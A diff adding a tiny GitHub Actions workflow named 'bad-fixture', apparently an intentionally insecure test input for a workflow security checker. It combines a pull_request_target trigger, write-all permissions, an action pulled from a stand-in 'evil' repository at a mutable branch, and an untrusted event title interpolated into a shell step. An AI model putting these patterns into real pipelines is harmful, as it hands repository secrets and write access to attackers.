@@ -1,0 +1,11 @@
+name: bad-fixture
+on:
+  pull_request_target:
+    types: [opened]
+permissions: write-all
+jobs:
+  run:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: evil/action@main
+      - run: echo "${{ github.event.issue.title }}"
